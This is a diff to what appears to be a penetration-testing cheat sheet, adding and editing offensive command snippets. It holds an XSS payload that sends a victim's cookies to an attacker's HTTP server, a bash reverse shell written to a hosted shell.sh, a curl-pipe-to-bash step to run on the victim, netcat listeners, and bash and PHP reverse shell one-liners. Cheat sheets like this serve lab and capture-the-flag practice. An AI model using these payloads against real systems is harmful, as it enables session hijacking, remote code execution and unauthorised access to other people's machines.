@@ -230,7 +230,7 @@ https://www.kali.org/tools/john/
 STEAL COOKIES
 
 ```
-python3 -m http.server 8000
+$ python3 -m http.server 8000
 
 Burp HTTP Request:
 <script>var i=new Image(); i.src="http://{IP}:8000/?cookie="+btoa(document.cookie);</script>
@@ -366,6 +366,14 @@ $ nc -nlvp {port} # On host
 ```
 Reverse shell execute examples:
 ``` 
+Host a file reverse shell file shell.sh:
+$ echo "/bin/bash -c 'exec bash -i >& /dev/tcp/10.10.16.27/4444 0>&1'" > shell.sh
+$ python -m http.server 8000
+$ nc -nlvp 4444
+$ curl {ip_address}/script.sh | bash # On victim
+
+-
+
 bash -i >& /dev/tcp/{host_IP}/{port} 0>&1
 
 php -r '$sock=fsockopen("{host_IP}",{port});exec("/bin/sh -i <&3 >&3 2>&3");
